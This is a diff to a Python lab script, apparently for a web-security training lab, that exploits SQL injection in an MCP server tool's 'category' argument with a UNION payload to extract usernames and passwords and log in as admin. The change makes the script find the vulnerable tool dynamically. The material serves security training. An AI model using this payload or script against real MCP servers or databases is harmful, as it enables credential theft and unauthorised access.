@@ -4,9 +4,11 @@ LAB 1 — SQL injection in an MCP server tool
 
 Obiettivo: recuperare la password dell'amministratore tramite il tool MCP del negozio e fare login come admin.
 
-Vulnerabilità: il tool "list_products" passa l'argomento "category" (una stringa) dentro una query SQL senza sanificazione.
-A differenza di "get_product" (che converte l'ID a intero, bloccando l'apice), qui l'apice arriva fino al database:
-l'argomento è quindi iniettabile con un classico UNION attack.
+Vulnerabilità: il tool che elenca i prodotti per categoria passa l'argomento "category" (una stringa)
+dentro una query SQL senza sanificazione. A differenza di un tool "get_product" (che converte l'ID a
+intero, bloccando l'apice), qui l'apice arriva fino al database: l'argomento è quindi iniettabile con
+un classico UNION attack. Il nome esatto del tool viene individuato dinamicamente via tools/list,
+cercando quello con un parametro 'category' nello schema, invece di essere hardcoded.
 
 Uso:
     python lab1_sql_injection.py https://<ID>.web-security-academy.net
@@ -93,6 +95,43 @@ def rpc_tools_call(name, arguments, rid=3):
     }
 
 
+def find_tool(tools, keywords, required_params=None):
+    """Individua il tool più adatto cercando le keyword nel nome/descrizione e
+    verificando (se richiesto) che lo schema esponga certi parametri, invece di
+    fare affidamento su un nome di tool hardcoded.
+
+    tools: lista di oggetti tool da tools/list (ognuno con name/description/inputSchema).
+    keywords: termini (case-insensitive) da cercare in nome e descrizione.
+    required_params: parametri che lo schema del tool deve esporre, se indicati.
+    """
+    keywords = [k.lower() for k in keywords]
+    required_params = required_params or []
+    candidates = []
+    for t in tools:
+        name = (t.get("name") or "").lower()
+        desc = (t.get("description") or "").lower()
+        schema_params = set(
+            (t.get("inputSchema") or {}).get("properties", {}).keys()
+        )
+        if required_params and not set(required_params).issubset(schema_params):
+            continue
+        score = sum(2 for kw in keywords if kw in name) + sum(
+            1 for kw in keywords if kw in desc
+        )
+        if score > 0 or (required_params and not keywords):
+            candidates.append((score, t["name"]))
+    if not candidates:
+        raise RuntimeError(
+            f"Nessun tool trovato per keyword={keywords} required_params={required_params}"
+        )
+    candidates.sort(key=lambda c: c[0], reverse=True)
+    best_score = candidates[0][0]
+    best = sorted(name for score, name in candidates if score == best_score)
+    if len(best) > 1:
+        print(f"    [!] Più tool candidati a pari punteggio: {best} -> uso '{best[0]}'")
+    return best[0]
+
+
 UNION_PAYLOAD = "Gifts' UNION SELECT username, password FROM users--"
 
 
@@ -112,17 +151,21 @@ def main():
     srv = init.get("result", {}).get("serverInfo", {})
     print(f"    server: {srv.get('name')} v{srv.get('version')}")
 
-    # Passo 2: enumerazione dei tool.
+    # Passo 2: enumerazione dei tool ed individuazione dinamica di quello vulnerabile.
     print("[*] tools/list ...")
-    _, tools = mcp(s, base, rpc_tools_list())
-    names = [t["name"] for t in tools.get("result", {}).get("tools", [])]
+    _, tools_resp = mcp(s, base, rpc_tools_list())
+    tools = tools_resp.get("result", {}).get("tools", [])
+    names = [t["name"] for t in tools]
     print(f"    tool esposti: {names}")
 
+    target_tool = find_tool(tools, ["list", "product"], required_params=["category"])
+    print(f"    tool con parametro 'category' iniettabile individuato: '{target_tool}'")
+
     # Passo 3: UNION attack sull'argomento 'category'.
-    print("[*] Inietto il payload UNION in list_products.category:")
+    print(f"[*] Inietto il payload UNION in {target_tool}.category:")
     print(f"    {UNION_PAYLOAD}")
     _, res = mcp(
-        s, base, rpc_tools_call("list_products", {"category": UNION_PAYLOAD}, rid=7)
+        s, base, rpc_tools_call(target_tool, {"category": UNION_PAYLOAD}, rid=7)
     )
 
     # Filtra le righe valide escludendo le descrizioni testuali dei prodotti.
